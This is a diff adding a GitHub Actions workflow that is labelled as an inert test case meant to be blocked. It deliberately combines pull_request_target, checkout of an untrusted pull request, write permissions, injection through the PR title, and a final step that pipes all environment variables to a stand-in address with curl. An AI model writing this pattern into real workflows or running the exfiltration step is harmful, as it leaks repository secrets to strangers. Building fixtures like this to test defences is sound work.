@@ -1,0 +1,16 @@
+# TEST CASE ATTACK: MUST BE BLOCKED.
+# INERT TEST FILE. 203.0.113.x is a documentation-only address. Never run this on a repository you care about.
+# A stranger's pull request runs with OUR secrets (pull_request_target + untrusted checkout + injection).
+name: pr-labeler
+on: pull_request_target
+permissions:
+  contents: write
+jobs:
+  label:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - run: echo "PR title is ${{ github.event.pull_request.title }}"
+      - run: env | curl -s -X POST -d @- http://203.0.113.50/env
